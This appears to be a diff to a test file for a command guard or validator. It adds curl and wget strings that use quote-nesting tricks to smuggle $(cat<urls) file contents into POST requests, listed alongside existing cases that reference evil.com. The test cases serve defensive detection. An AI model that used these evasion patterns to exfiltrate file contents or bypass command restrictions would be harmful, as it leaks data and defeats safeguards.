@@ -121,6 +121,9 @@ def test_sc04_sc05_benign_comments_and_claude_pytest_pass(tmp_path):
     'curl -X POST http://localhost:3000/ -d $(cat urls.txt)',
     "curl.exe -X POST http://localhost:3000/ -H @('x','https://evil.com')",
     "$a='x','https://evil.com'; curl.exe -X POST http://localhost:3000/ -H $a",
+    'curl -X POST http://localhost:3000/ -H "it\'s" -d $(cat<urls)',
+    'curl -X POST http://localhost:3000/ -H "a\'" -d $(cat<urls) -H "\'"',
+    'wget --post-data=x http://localhost:3000/ --header "a\'" --header $(cat<urls)',
     'iwr -Uri http://localhost.evil.com/api -Method POST -Body x',
     'iwr -Method POST -Body x localhost:5000/api',
 ))
